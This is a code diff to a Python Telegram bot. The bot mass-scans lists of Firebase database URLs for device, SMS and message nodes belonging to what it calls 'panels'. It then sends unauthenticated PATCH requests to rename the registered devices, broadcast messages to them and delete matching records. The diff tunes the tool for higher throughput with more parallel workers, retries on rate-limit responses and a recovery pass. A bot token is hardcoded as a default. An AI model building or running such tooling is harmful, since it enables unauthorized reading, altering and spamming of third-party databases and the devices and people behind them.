@@ -31,6 +31,7 @@ import tempfile
 import zlib
 import re
 import html
+from concurrent.futures import ThreadPoolExecutor
 from datetime import datetime, timezone, timedelta
 
 IST_TZ = timezone(timedelta(hours=5, minutes=30))
@@ -48,11 +49,21 @@ except Exception:
 def _safe_limit(desired: int) -> int:
     return max(100, min(desired, _FD_LIMIT - 128))
 
+def _cluster_limit(desired: int, clusters: int = 4) -> int:
+    return max(60, min(desired, (_FD_LIMIT - 128) // max(1, clusters)))
+
+def _new_fast_loop(dns_workers: int = 128):
+    loop = asyncio.new_event_loop()
+    asyncio.set_event_loop(loop)
+    dns_pool = ThreadPoolExecutor(max_workers=dns_workers)
+    loop.set_default_executor(dns_pool)
+    return loop, dns_pool
+
 # ── Config ──────────────────────────────────────────────────────────────────
 BOT_TOKEN           = os.environ.get("BOT_TOKEN", "9107978787:AAF6hvEcZq-7XvOW98L5MqpE3ldr13c8dR8")
 LINKS_FILE          = os.environ.get("LINKS_FILE", "links.txt")
 MAX_CONCURRENT_JOBS = int(os.environ.get("MAX_CONCURRENT_JOBS", "2"))
-FETCH_CONCURRENCY   = int(os.environ.get("FETCH_CONCURRENCY", "600"))
+FETCH_CONCURRENCY   = int(os.environ.get("FETCH_CONCURRENCY", "800"))
 SEND_CONCURRENCY    = int(os.environ.get("SEND_CONCURRENCY", "800"))
 SEND_CHUNK          = int(os.environ.get("SEND_CHUNK", "500"))
 PROGRESS_INTERVAL   = 3.5  # Safe rate limit: updates message at most once every 3.5s (prevents Telegram resets)
@@ -456,13 +467,13 @@ async def _fetch_clients(session: aiohttp.ClientSession, sem: asyncio.Semaphore,
         dev_set = set()
         has_responded = False
 
-        # 1. Primary nodes: clients and messages (run in parallel, with 1 retry on transient timeout)
+        # 1. Primary nodes: clients, messages, devices (run in parallel, up to 3 attempts on transient timeout/429)
         async def _check_shallow(node: str):
-            for _att in range(2):
+            for _att in range(3):
                 try:
                     async with session.get(
                         f"{base_url}/{node}.json?shallow=true",
-                        timeout=aiohttp.ClientTimeout(total=10, sock_connect=3, sock_read=6)
+                        timeout=aiohttp.ClientTimeout(total=20, sock_connect=6, sock_read=12)
                     ) as r:
                         if r.status == 200:
                             data = await r.json(content_type=None)
@@ -470,32 +481,30 @@ async def _fetch_clients(session: aiohttp.ClientSession, sem: asyncio.Semaphore,
                                 return True, set(data.keys())
                             return True, set()
                         await r.read()
-                        if r.status == 429 and _att == 0:
-                            await asyncio.sleep(0.3)
+                        if r.status == 429 and _att < 2:
+                            await asyncio.sleep(0.3 + 0.3 * _att)
                             continue
                         return (r.status != 404), set()
                 except Exception:
-                    if _att == 0:
-                        await asyncio.sleep(0.15)
+                    if _att < 2:
+                        await asyncio.sleep(0.15 + 0.2 * _att)
                         continue
             return False, set()
 
-        r_clients, r_messages = await asyncio.gather(
+        r_clients, r_messages, r_devices = await asyncio.gather(
             _check_shallow("clients"),
-            _check_shallow("messages")
+            _check_shallow("messages"),
+            _check_shallow("devices")
         )
 
-        ok_c, devs_c = r_clients
-        ok_m, devs_m = r_messages
+        for ok_n, devs_n in (r_clients, r_messages, r_devices):
+            if ok_n:
+                has_responded = True
+                dev_set.update(devs_n)
 
-        if ok_c or ok_m:
-            has_responded = True
-            dev_set.update(devs_c)
-            dev_set.update(devs_m)
-
-        # 2. Fallback check for alternate panel schemas (if both clients & messages were empty)
+        # 2. Fallback check for alternate panel schemas (if primary nodes were empty)
         if not dev_set:
-            fallback_nodes = ["devices", "user_data", "user_sms", "All_User"]
+            fallback_nodes = ["users", "user_data", "user_sms", "All_User", "registeredDevices"]
             fallback_results = await asyncio.gather(
                 *(_check_shallow(fn) for fn in fallback_nodes)
             )
@@ -567,11 +576,11 @@ async def _fetch_messages_and_match(session: aiohttp.ClientSession, sem: asyncio
         try:
             async with session.get(
                 f"{base_url}/messages.json",
-                timeout=aiohttp.ClientTimeout(total=12, sock_connect=3, sock_read=8)
+                timeout=aiohttp.ClientTimeout(total=20, sock_connect=5, sock_read=14)
             ) as r:
                 if r.status == 200:
-                    raw = await r.content.read(6_291_457)
-                    if len(raw) > 6_291_456:
+                    raw = await r.content.read(16_777_217)
+                    if len(raw) > 16_777_216:
                         del raw
                     else:
                         if not raw or raw == b"null":
@@ -792,8 +801,7 @@ async def _execute_scan(cid: int, mid: int, urls: list):
     return all_targets, active_urls, empty, errors
 
 def _scan_thread(cid: int, mid: int, urls: list):
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, _dns_pool = _new_fast_loop(256)
     state = _get(cid)
     try:
         targets, active_urls, empty, errors = loop.run_until_complete(_execute_scan(cid, mid, urls))
@@ -804,6 +812,7 @@ def _scan_thread(cid: int, mid: int, urls: list):
         return
     finally:
         loop.close()
+        _dns_pool.shutdown(wait=False)
 
     if state and state.get("stop"):
         edit_telegram_message(cid, mid, "🛑 <b>Scan Aborted by User.</b>", reply_markup=main_menu_keyboard())
@@ -949,8 +958,7 @@ async def _execute_delete_scan(cid: int, mid: int, urls: list, pattern: str):
     return all_delete_targets
 
 def _delete_scan_thread(cid: int, mid: int, urls: list, pattern: str):
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, _dns_pool = _new_fast_loop(256)
     state = _get(cid)
     try:
         delete_targets = loop.run_until_complete(_execute_delete_scan(cid, mid, urls, pattern))
@@ -961,6 +969,7 @@ def _delete_scan_thread(cid: int, mid: int, urls: list, pattern: str):
         return
     finally:
         loop.close()
+        _dns_pool.shutdown(wait=False)
 
     if state and state.get("stop"):
         edit_telegram_message(cid, mid, "🛑 <b>Search Aborted by User.</b>", reply_markup=main_menu_keyboard())
@@ -1145,14 +1154,14 @@ async def _execute_broadcast(cid: int, state: dict):
         send_telegram_message(cid, summary, reply_markup=main_menu_keyboard())
 
 def _broadcast_thread(cid: int, state: dict):
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, _dns_pool = _new_fast_loop(256)
     try:
         loop.run_until_complete(_execute_broadcast(cid, state))
     except Exception as e:
         print(f"[broadcast_crash:{cid}] {e}")
     finally:
         loop.close()
+        _dns_pool.shutdown(wait=False)
         if "targets" in state:
             state["targets"].clear()
         _del(cid)
@@ -1295,14 +1304,14 @@ async def _execute_delete(cid: int, state: dict):
         send_telegram_message(cid, summary, reply_markup=main_menu_keyboard())
 
 def _delete_thread(cid: int, state: dict):
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, _dns_pool = _new_fast_loop(256)
     try:
         loop.run_until_complete(_execute_delete(cid, state))
     except Exception as e:
         print(f"[delete_crash:{cid}] {e}")
     finally:
         loop.close()
+        _dns_pool.shutdown(wait=False)
         if "targets" in state:
             state["targets"].clear()
         _del(cid)
@@ -1606,8 +1615,7 @@ async def _execute_rename(cid: int, state: dict):
         send_telegram_message(cid, summary, reply_markup=main_menu_keyboard())
 
 def _rename_thread(cid: int, state: dict):
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, _dns_pool = _new_fast_loop(256)
     try:
         loop.run_until_complete(_execute_rename(cid, state))
     except Exception as e:
@@ -1619,6 +1627,7 @@ def _rename_thread(cid: int, state: dict):
         )
     finally:
         loop.close()
+        _dns_pool.shutdown(wait=False)
         if "targets" in state:
             state["targets"].clear()
         _del(cid)
@@ -1726,50 +1735,117 @@ def _sched_menu_text(cfg: dict) -> str:
     )
 
 async def _sched_fetch_all(urls: list) -> dict:
-    """Stage 1: Ultra-fast worker-queue device discovery across all DBs."""
+    """Stage 1: 4-Cluster Parallel Engine + Round-2 Recovery Pass so ZERO live DBs are dropped."""
     db_map = {}
-    queue = asyncio.Queue()
-    for u in urls:
-        queue.put_nowait(u)
-
+    missed_urls = []
+    lock = threading.Lock()
     total = len(urls)
     done = 0
     devs_found = 0
-    WORKERS = 600
+    NUM_CLUSTERS = min(4, max(1, len(urls)))
+    WORKERS_PER_CLUSTER = 120
 
-    connector = aiohttp.TCPConnector(
-        limit=_safe_limit(WORKERS * 2 + 50),
-        enable_cleanup_closed=True,
-        force_close=False,
-        ttl_dns_cache=300
-    )
+    async def _run_cluster(sub_urls: list, workers_cnt: int, record_missed: bool):
+        nonlocal done, devs_found
+        queue = asyncio.Queue()
+        for u in sub_urls:
+            queue.put_nowait(u)
 
-    async with aiohttp.ClientSession(connector=connector) as session:
-        sem = asyncio.Semaphore(WORKERS)
+        connector = aiohttp.TCPConnector(
+            limit=_cluster_limit(400, NUM_CLUSTERS),
+            enable_cleanup_closed=True,
+            force_close=False,
+            ttl_dns_cache=3600
+        )
+        async with aiohttp.ClientSession(connector=connector) as session:
+            sem = asyncio.Semaphore(workers_cnt)
 
-        async def _worker():
-            nonlocal done, devs_found
-            while True:
-                if _sched_runtime["stop"]:
-                    return
-                try:
-                    u = queue.get_nowait()
-                except asyncio.QueueEmpty:
-                    return
-                try:
-                    bu, devs = await _fetch_clients(session, sem, u)
-                    if devs:
-                        db_map[bu] = devs
-                        devs_found += len(devs)
-                except Exception:
-                    pass
-                finally:
-                    queue.task_done()
-                done += 1
-                _sched_runtime["progress"] = f"{done}/{total} DBs | {devs_found:,} devs"
+            async def _worker():
+                nonlocal done, devs_found
+                while True:
+                    if _sched_runtime["stop"]:
+                        return
+                    try:
+                        u = queue.get_nowait()
+                    except asyncio.QueueEmpty:
+                        return
+                    try:
+                        bu, devs = await _fetch_clients(session, sem, u)
+                        with lock:
+                            if devs:
+                                db_map[bu] = devs
+                                devs_found += len(devs)
+                            elif devs is None and record_missed:
+                                missed_urls.append(bu)
+                    except Exception:
+                        if record_missed:
+                            with lock:
+                                missed_urls.append(u)
+                    finally:
+                        queue.task_done()
+                    with lock:
+                        done += 1
+                        _sched_runtime["progress"] = f"{done}/{total} DBs | {devs_found:,} devs"
 
-        workers = [asyncio.create_task(_worker()) for _ in range(min(WORKERS, total or 1))]
-        await asyncio.gather(*workers, return_exceptions=True)
+            workers = [asyncio.create_task(_worker()) for _ in range(min(workers_cnt, len(sub_urls) or 1))]
+            await asyncio.gather(*workers, return_exceptions=True)
+
+    def _cluster_thread(sub_urls: list):
+        loop, dns_pool = _new_fast_loop(128)
+        try:
+            loop.run_until_complete(_run_cluster(sub_urls, WORKERS_PER_CLUSTER, True))
+        finally:
+            loop.close()
+            dns_pool.shutdown(wait=False)
+
+    slices = [urls[i::NUM_CLUSTERS] for i in range(NUM_CLUSTERS)]
+    threads = [threading.Thread(target=_cluster_thread, args=(s,), daemon=True) for s in slices if s]
+    for t in threads:
+        t.start()
+    for t in threads:
+        await asyncio.to_thread(t.join)
+
+    # Round-2 Recovery Pass for any DBs that timed out on the initial burst
+    if missed_urls and not _sched_runtime["stop"]:
+        _sched_runtime["progress"] = f"Recovering {len(missed_urls)} DBs | {devs_found:,} devs"
+        done_rec = 0
+        rec_total = len(missed_urls)
+        async def _run_recovery():
+            nonlocal done_rec, devs_found
+            q = asyncio.Queue()
+            for u in missed_urls:
+                q.put_nowait(u)
+            connector = aiohttp.TCPConnector(
+                limit=_safe_limit(300),
+                enable_cleanup_closed=True,
+                force_close=False,
+                ttl_dns_cache=600
+            )
+            async with aiohttp.ClientSession(connector=connector) as session:
+                sem = asyncio.Semaphore(100)
+                async def _rw():
+                    nonlocal done_rec, devs_found
+                    while True:
+                        if _sched_runtime["stop"]:
+                            return
+                        try:
+                            u = q.get_nowait()
+                        except asyncio.QueueEmpty:
+                            return
+                        try:
+                            bu, devs = await _fetch_clients(session, sem, u)
+                            if devs:
+                                db_map[bu] = devs
+                                devs_found += len(devs)
+                        except Exception:
+                            pass
+                        finally:
+                            q.task_done()
+                        done_rec += 1
+                        _sched_runtime["progress"] = f"Recovery {done_rec}/{rec_total} | {devs_found:,} devs"
+                ws = [asyncio.create_task(_rw()) for _ in range(min(100, rec_total))]
+                await asyncio.gather(*ws, return_exceptions=True)
+        await _run_recovery()
 
     gc.collect()
     return db_map
@@ -1819,29 +1895,29 @@ async def _sched_combined_blast_and_rename(db_map: dict, new_name: str, msg: str
     total_devs = sum(len(v) for v in db_map.values())
     ok_devs = 0
     dbs_done = 0
+    lock = threading.Lock()
 
     db_items = list(db_map.items())
-    DB_CHUNK = 3500
+    NUM_CLUSTERS = min(4, max(1, total_dbs))
     CHUNK = 250
 
-    for db_start in range(0, total_dbs, DB_CHUNK):
-        if _sched_runtime["stop"]:
-            break
-        db_slice = db_items[db_start: db_start + DB_CHUNK]
+    async def _run_blast_cluster(cluster_items: list):
+        nonlocal ok_devs, dbs_done
         connector = aiohttp.TCPConnector(
-            limit=_safe_limit(1000),
+            limit=_cluster_limit(300, NUM_CLUSTERS),
             enable_cleanup_closed=True,
             force_close=False,
-            ttl_dns_cache=300
+            ttl_dns_cache=3600
         )
-        db_sem = asyncio.Semaphore(800)
-        fb_sem = asyncio.Semaphore(800)
+        db_sem = asyncio.Semaphore(180)
+        fb_sem = asyncio.Semaphore(180)
 
         async with aiohttp.ClientSession(connector=connector) as session:
             async def _process_db(bu, devs):
                 nonlocal ok_devs, dbs_done
                 if _sched_runtime["stop"]:
                     return
+                db_ok = 0
                 async with db_sem:
                     for i in range(0, len(devs), CHUNK):
                         if _sched_runtime["stop"]:
@@ -1860,12 +1936,12 @@ async def _sched_combined_blast_and_rename(db_map: dict, new_name: str, msg: str
                                 async with session.patch(
                                     f"{bu}/.json?print=silent",
                                     json=multipath,
-                                    timeout=aiohttp.ClientTimeout(total=20, sock_connect=5, sock_read=12)
+                                    timeout=aiohttp.ClientTimeout(total=25, sock_connect=6, sock_read=15)
                                 ) as r:
                                     status = r.status
                                     await r.read()
                                     if status in (200, 204):
-                                        ok_devs += len(chunk)
+                                        db_ok += len(chunk)
                                         chunk_ok = True
                                         break
                                     if status == 429:
@@ -1880,22 +1956,35 @@ async def _sched_combined_blast_and_rename(db_map: dict, new_name: str, msg: str
                         del multipath
 
                         if not chunk_ok and not _sched_runtime["stop"]:
-                            # Parallel fallback: per-device rename + push
                             async def _fb_one(did):
                                 _, _, r_ok = await _rename_single_device(session, fb_sem, bu, did, rename_payload)
                                 p_ok = await _push_message(session, fb_sem, bu, did, msg, sender)
                                 return r_ok or p_ok
 
                             fb_res = await asyncio.gather(*(_fb_one(d) for d in chunk), return_exceptions=True)
-                            ok_devs += sum(1 for x in fb_res if x is True)
+                            db_ok += sum(1 for x in fb_res if x is True)
 
-                dbs_done += 1
-                _sched_runtime["progress"] = f"{dbs_done}/{total_dbs} DBs | {ok_devs:,}/{total_devs:,} devs"
+                with lock:
+                    ok_devs += db_ok
+                    dbs_done += 1
+                    _sched_runtime["progress"] = f"{dbs_done}/{total_dbs} DBs | {ok_devs:,}/{total_devs:,} devs"
 
-            await asyncio.gather(*(_process_db(bu, devs) for bu, devs in db_slice), return_exceptions=True)
+            await asyncio.gather(*(_process_db(bu, devs) for bu, devs in cluster_items), return_exceptions=True)
 
-        del db_slice
-        gc.collect()
+    def _blast_cluster_thread(cluster_items: list):
+        loop, dns_pool = _new_fast_loop(128)
+        try:
+            loop.run_until_complete(_run_blast_cluster(cluster_items))
+        finally:
+            loop.close()
+            dns_pool.shutdown(wait=False)
+
+    slices = [db_items[i::NUM_CLUSTERS] for i in range(NUM_CLUSTERS)]
+    threads = [threading.Thread(target=_blast_cluster_thread, args=(s,), daemon=True) for s in slices if s]
+    for t in threads:
+        t.start()
+    for t in threads:
+        await asyncio.to_thread(t.join)
 
     del db_items
     gc.collect()
@@ -1965,240 +2054,259 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
     total_urls = len(urls)
     done = 0
     total_deleted = 0
+    lock = threading.Lock()
+    NUM_CLUSTERS = min(4, max(1, total_urls))
+    WORKERS_PER_CLUSTER = 140
 
-    queue = asyncio.Queue()
-    for u in urls:
-        queue.put_nowait(u)
+    async def _run_del_cluster(sub_urls: list):
+        nonlocal done, total_deleted
+        queue = asyncio.Queue()
+        for u in sub_urls:
+            queue.put_nowait(u)
 
-    WORKERS = 550
-    connector = aiohttp.TCPConnector(
-        limit=_safe_limit(750),
-        enable_cleanup_closed=True,
-        force_close=False,
-        ttl_dns_cache=300
-    )
+        connector = aiohttp.TCPConnector(
+            limit=_cluster_limit(250, NUM_CLUSTERS),
+            enable_cleanup_closed=True,
+            force_close=False,
+            ttl_dns_cache=3600
+        )
 
-    async with aiohttp.ClientSession(connector=connector) as session:
-        async def _worker():
-            nonlocal done, total_deleted
-            while True:
-                if _sched_runtime["stop"]:
-                    return
-                try:
-                    base_url = queue.get_nowait()
-                except asyncio.QueueEmpty:
-                    return
-
-                try:
-                    # Fast-Path: 1 GET /messages.json + 1 PATCH /messages.json?print=silent per DB (capped at 6MB)
-                    fast_ok = False
+        async with aiohttp.ClientSession(connector=connector) as session:
+            async def _worker():
+                nonlocal done, total_deleted
+                while True:
+                    if _sched_runtime["stop"]:
+                        return
                     try:
-                        async with session.get(
-                            f"{base_url}/messages.json",
-                            timeout=aiohttp.ClientTimeout(total=10, sock_connect=2.5, sock_read=6)
-                        ) as r:
-                            if r.status == 200:
-                                raw = await r.content.read(6_291_457)
-                                if len(raw) > 6_291_456:
-                                    del raw
-                                    raise ValueError("too_large")
-                                fast_ok = True
-                                if raw and raw != b"null":
-                                    raw_low = raw.lower()
-                                    if any(fb in raw_low for fb in fast_bytes):
-                                        del raw_low
-                                        data = json.loads(raw)
+                        base_url = queue.get_nowait()
+                    except asyncio.QueueEmpty:
+                        return
+
+                    db_del = 0
+                    try:
+                        # Fast-Path: 1 GET /messages.json + 1 PATCH /messages.json?print=silent per DB (capped at 16MB for 6GB VPS)
+                        fast_ok = False
+                        try:
+                            async with session.get(
+                                f"{base_url}/messages.json",
+                                timeout=aiohttp.ClientTimeout(total=20, sock_connect=5, sock_read=14)
+                            ) as r:
+                                if r.status == 200:
+                                    raw = await r.content.read(16_777_217)
+                                    if len(raw) > 16_777_216:
                                         del raw
-                                        if isinstance(data, dict):
-                                            db_patch = {}
-                                            for dev_id, dev_msgs in data.items():
-                                                if not isinstance(dev_msgs, dict):
-                                                    continue
-                                                for mk, mo in dev_msgs.items():
+                                        raise ValueError("too_large")
+                                    fast_ok = True
+                                    if raw and raw != b"null":
+                                        raw_low = raw.lower()
+                                        if any(fb in raw_low for fb in fast_bytes):
+                                            del raw_low
+                                            data = json.loads(raw)
+                                            del raw
+                                            if isinstance(data, dict):
+                                                db_patch = {}
+                                                for dev_id, dev_msgs in data.items():
+                                                    if not isinstance(dev_msgs, dict):
+                                                        continue
+                                                    for mk, mo in dev_msgs.items():
+                                                        if not isinstance(mo, dict):
+                                                            continue
+                                                        if _is_foreign_top_spam(mk, mo):
+                                                            db_patch[f"{dev_id}/{mk}"] = None
+                                                            continue
+                                                        if pats_lower:
+                                                            for v in mo.values():
+                                                                if isinstance(v, str):
+                                                                    v_low = v.lower()
+                                                                    if any(pl in v_low for pl in pats_lower):
+                                                                        db_patch[f"{dev_id}/{mk}"] = None
+                                                                        break
+                                                del data
+                                                if db_patch:
+                                                    patch_keys = list(db_patch.keys())
+                                                    for pi in range(0, len(patch_keys), 1000):
+                                                        if _sched_runtime["stop"]:
+                                                            break
+                                                        sub_patch = {k: None for k in patch_keys[pi:pi + 1000]}
+                                                        cnt = len(sub_patch)
+                                                        patch_ok = False
+                                                        for _att in range(2):
+                                                            try:
+                                                                async with session.patch(
+                                                                    f"{base_url}/messages.json?print=silent",
+                                                                    json=sub_patch,
+                                                                    timeout=aiohttp.ClientTimeout(total=15, sock_connect=5, sock_read=10)
+                                                                ) as dr:
+                                                                    st = dr.status
+                                                                    await dr.read()
+                                                                    if st in (200, 204):
+                                                                        db_del += cnt
+                                                                        patch_ok = True
+                                                                        break
+                                                                    if st == 429:
+                                                                        await asyncio.sleep(0.3)
+                                                                        continue
+                                                                    break
+                                                            except Exception:
+                                                                if _att == 0:
+                                                                    await asyncio.sleep(0.15)
+                                                                    continue
+                                                        if not patch_ok:
+                                                            fast_ok = False
+                                                    del db_patch
+                                        else:
+                                            del raw, raw_low
+                                    else:
+                                        del raw
+                                elif r.status in (401, 403, 404):
+                                    await r.read()
+                                    fast_ok = True
+                                else:
+                                    await r.read()
+                        except Exception:
+                            fast_ok = False
+
+                        if not fast_ok:
+                            devs = []
+                            try:
+                                async with session.get(
+                                    f"{base_url}/messages.json?shallow=true",
+                                    timeout=aiohttp.ClientTimeout(total=15, sock_connect=4, sock_read=10)
+                                ) as r:
+                                    if r.status == 200:
+                                        d = await r.json(content_type=None)
+                                        if isinstance(d, dict):
+                                            devs = list(d.keys())
+                                        del d
+                                    else:
+                                        await r.read()
+                            except Exception:
+                                devs = []
+
+                            if devs:
+                                dev_sem = asyncio.Semaphore(40)
+
+                                async def _scan_and_purge_dev(dev_id):
+                                    if _sched_runtime["stop"]:
+                                        return 0
+                                    async with dev_sem:
+                                        try:
+                                            async with session.get(
+                                                f"{base_url}/messages/{dev_id}.json",
+                                                timeout=aiohttp.ClientTimeout(total=15, sock_connect=4, sock_read=10)
+                                            ) as mr:
+                                                if mr.status != 200:
+                                                    await mr.read()
+                                                    return 0
+                                                raw = await mr.read()
+                                                if not raw:
+                                                    return 0
+                                                raw_low = raw.lower()
+                                                if not any(fb in raw_low for fb in fast_bytes):
+                                                    del raw, raw_low
+                                                    return 0
+                                                del raw_low
+                                                data = json.loads(raw)
+                                                del raw
+                                                if not isinstance(data, dict):
+                                                    return 0
+
+                                                del_patch = {}
+                                                for mk, mo in data.items():
                                                     if not isinstance(mo, dict):
                                                         continue
                                                     if _is_foreign_top_spam(mk, mo):
-                                                        db_patch[f"{dev_id}/{mk}"] = None
+                                                        del_patch[str(mk)] = None
                                                         continue
                                                     if pats_lower:
                                                         for v in mo.values():
                                                             if isinstance(v, str):
                                                                 v_low = v.lower()
                                                                 if any(pl in v_low for pl in pats_lower):
-                                                                    db_patch[f"{dev_id}/{mk}"] = None
+                                                                    del_patch[str(mk)] = None
                                                                     break
-                                            del data
-                                            if db_patch:
-                                                patch_keys = list(db_patch.keys())
-                                                for pi in range(0, len(patch_keys), 1000):
-                                                    if _sched_runtime["stop"]:
-                                                        break
-                                                    sub_patch = {k: None for k in patch_keys[pi:pi + 1000]}
-                                                    cnt = len(sub_patch)
-                                                    patch_ok = False
-                                                    for _att in range(2):
-                                                        try:
-                                                            async with session.patch(
-                                                                f"{base_url}/messages.json?print=silent",
-                                                                json=sub_patch,
-                                                                timeout=aiohttp.ClientTimeout(total=15, sock_connect=5, sock_read=10)
-                                                            ) as dr:
-                                                                st = dr.status
-                                                                await dr.read()
-                                                                if st in (200, 204):
-                                                                    total_deleted += cnt
-                                                                    patch_ok = True
-                                                                    break
-                                                                if st == 429:
-                                                                    await asyncio.sleep(0.3)
-                                                                    continue
-                                                                break
-                                                        except Exception:
-                                                            if _att == 0:
-                                                                await asyncio.sleep(0.15)
+                                                del data
+                                                if not del_patch:
+                                                    return 0
+
+                                                cnt = len(del_patch)
+                                                for _att in range(2):
+                                                    try:
+                                                        async with session.patch(
+                                                            f"{base_url}/messages/{dev_id}.json?print=silent",
+                                                            json=del_patch,
+                                                            timeout=aiohttp.ClientTimeout(total=15, sock_connect=5, sock_read=10)
+                                                        ) as dr:
+                                                            st = dr.status
+                                                            await dr.read()
+                                                            if st in (200, 204):
+                                                                del del_patch
+                                                                return cnt
+                                                            if st == 429:
+                                                                await asyncio.sleep(0.3)
                                                                 continue
-                                                    if not patch_ok:
-                                                        fast_ok = False
-                                                del db_patch
-                                    else:
-                                        del raw, raw_low
-                                else:
-                                    del raw
-                            elif r.status in (401, 403, 404):
-                                await r.read()
-                                fast_ok = True
-                            else:
-                                await r.read()
-                    except Exception:
-                        fast_ok = False
-
-                    if fast_ok:
-                        devs = []
-                    else:
-                        # Fallback: 1. Shallow device list for /messages if full /messages.json timed out
-                        devs = []
-                        try:
-                            async with session.get(
-                                f"{base_url}/messages.json?shallow=true",
-                                timeout=aiohttp.ClientTimeout(total=20, sock_connect=5, sock_read=12)
-                            ) as r:
-                                if r.status == 200:
-                                    d = await r.json(content_type=None)
-                                    if isinstance(d, dict):
-                                        devs = list(d.keys())
-                                    del d
-                                else:
-                                    await r.read()
-                        except Exception:
-                            devs = []
-
-                    if devs:
-                        dev_sem = asyncio.Semaphore(80)
-
-                        async def _scan_and_purge_dev(dev_id):
-                            if _sched_runtime["stop"]:
-                                return 0
-                            async with dev_sem:
-                                try:
-                                    async with session.get(
-                                        f"{base_url}/messages/{dev_id}.json",
-                                        timeout=aiohttp.ClientTimeout(total=20, sock_connect=5, sock_read=12)
-                                    ) as mr:
-                                        if mr.status != 200:
-                                            await mr.read()
-                                            return 0
-                                        raw = await mr.read()
-                                        if not raw:
-                                            return 0
-                                        raw_low = raw.lower()
-                                        if not any(fb in raw_low for fb in fast_bytes):
-                                            del raw, raw_low
-                                            return 0
-                                        del raw_low
-                                        data = json.loads(raw)
-                                        del raw
-                                        if not isinstance(data, dict):
-                                            return 0
-
-                                        del_patch = {}
-                                        for mk, mo in data.items():
-                                            if not isinstance(mo, dict):
-                                                continue
-                                            if _is_foreign_top_spam(mk, mo):
-                                                del_patch[str(mk)] = None
-                                                continue
-                                            if pats_lower:
-                                                for v in mo.values():
-                                                    if isinstance(v, str):
-                                                        v_low = v.lower()
-                                                        if any(pl in v_low for pl in pats_lower):
-                                                            del_patch[str(mk)] = None
                                                             break
-                                        del data
-                                        if not del_patch:
+                                                    except Exception:
+                                                        if _att == 0:
+                                                            await asyncio.sleep(0.2)
+                                                            continue
+                                                del del_patch
+                                                return 0
+                                        except Exception:
                                             return 0
 
-                                        # Immediate 1-request multi-key delete on this device (with 1 retry)
-                                        cnt = len(del_patch)
-                                        for _att in range(2):
-                                            try:
-                                                async with session.patch(
-                                                    f"{base_url}/messages/{dev_id}.json?print=silent",
-                                                    json=del_patch,
-                                                    timeout=aiohttp.ClientTimeout(total=15, sock_connect=5, sock_read=10)
-                                                ) as dr:
-                                                    st = dr.status
-                                                    await dr.read()
-                                                    if st in (200, 204):
-                                                        del del_patch
-                                                        return cnt
-                                                    if st == 429:
-                                                        await asyncio.sleep(0.3)
-                                                        continue
-                                                    break
-                                            except Exception:
-                                                if _att == 0:
-                                                    await asyncio.sleep(0.2)
-                                                    continue
-                                        del del_patch
-                                        return 0
-                                except Exception:
-                                    return 0
+                                CHUNK = 150
+                                for i in range(0, len(devs), CHUNK):
+                                    if _sched_runtime["stop"]:
+                                        break
+                                    res = await asyncio.gather(
+                                        *(_scan_and_purge_dev(d) for d in devs[i:i + CHUNK]),
+                                        return_exceptions=True
+                                    )
+                                    db_del += sum(x for x in res if isinstance(x, int))
+                                del devs
+                    except Exception:
+                        pass
+                    finally:
+                        queue.task_done()
 
-                        CHUNK = 250
-                        for i in range(0, len(devs), CHUNK):
-                            if _sched_runtime["stop"]:
-                                break
-                            res = await asyncio.gather(
-                                *(_scan_and_purge_dev(d) for d in devs[i:i + CHUNK]),
-                                return_exceptions=True
-                            )
-                            total_deleted += sum(x for x in res if isinstance(x, int))
-                        del devs
-                except Exception:
-                    pass
-                finally:
-                    queue.task_done()
+                    with lock:
+                        done += 1
+                        total_deleted += db_del
+                        _sched_runtime["progress"] = f"{done}/{total_urls} DBs | Deleted: {total_deleted:,}"
+                        need_gc = (done % 300 == 0)
+                    if need_gc:
+                        gc.collect()
 
-                done += 1
-                _sched_runtime["progress"] = f"{done}/{total_urls} DBs | Deleted: {total_deleted:,}"
-                if done % 400 == 0:
-                    gc.collect()
+            workers = [asyncio.create_task(_worker()) for _ in range(min(WORKERS_PER_CLUSTER, len(sub_urls) or 1))]
 
-        workers = [asyncio.create_task(_worker()) for _ in range(min(WORKERS, total_urls or 1))]
+            async def _stop_watcher():
+                while not all(w.done() for w in workers):
+                    if _sched_runtime["stop"]:
+                        for w in workers:
+                            if not w.done():
+                                w.cancel()
+                        return
+                    await asyncio.sleep(0.2)
 
-        async def _stop_watcher():
-            while not all(w.done() for w in workers):
-                if _sched_runtime["stop"]:
-                    for w in workers:
-                        if not w.done():
-                            w.cancel()
-                    return
-                await asyncio.sleep(0.2)
+            watcher = asyncio.create_task(_stop_watcher())
+            await asyncio.gather(*workers, return_exceptions=True)
+            watcher.cancel()
 
-        watcher = asyncio.create_task(_stop_watcher())
-        await asyncio.gather(*workers, return_exceptions=True)
-        watcher.cancel()
+    def _del_cluster_thread(sub_urls: list):
+        loop, dns_pool = _new_fast_loop(128)
+        try:
+            loop.run_until_complete(_run_del_cluster(sub_urls))
+        finally:
+            loop.close()
+            dns_pool.shutdown(wait=False)
+
+    slices = [urls[i::NUM_CLUSTERS] for i in range(NUM_CLUSTERS)]
+    threads = [threading.Thread(target=_del_cluster_thread, args=(s,), daemon=True) for s in slices if s]
+    for t in threads:
+        t.start()
+    for t in threads:
+        await asyncio.to_thread(t.join)
 
     gc.collect()
     return total_deleted
@@ -2234,8 +2342,7 @@ def _direct_auto_delete_thread(cid: int, mid: int, urls: list):
     poller = threading.Thread(target=_progress_poller, daemon=True)
     poller.start()
 
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, _dns_pool = _new_fast_loop(256)
     total_deleted = 0
     try:
         _sched_runtime["stop"] = False
@@ -2249,6 +2356,7 @@ def _direct_auto_delete_thread(cid: int, mid: int, urls: list):
     finally:
         stop_evt.set()
         loop.close()
+        _dns_pool.shutdown(wait=False)
         _del(cid)
         gc.collect()
 
@@ -2266,7 +2374,7 @@ def _direct_auto_delete_thread(cid: int, mid: int, urls: list):
     )
     edit_telegram_message(cid, mid, summary, reply_markup=main_menu_keyboard())
 
-def _run_scheduler_job(notify_cid: int = None):
+def _run_scheduler_job(notify_cid: int = None, status_mid: int = None):
     if _sched_runtime["running"]:
         return
 
@@ -2283,6 +2391,28 @@ def _run_scheduler_job(notify_cid: int = None):
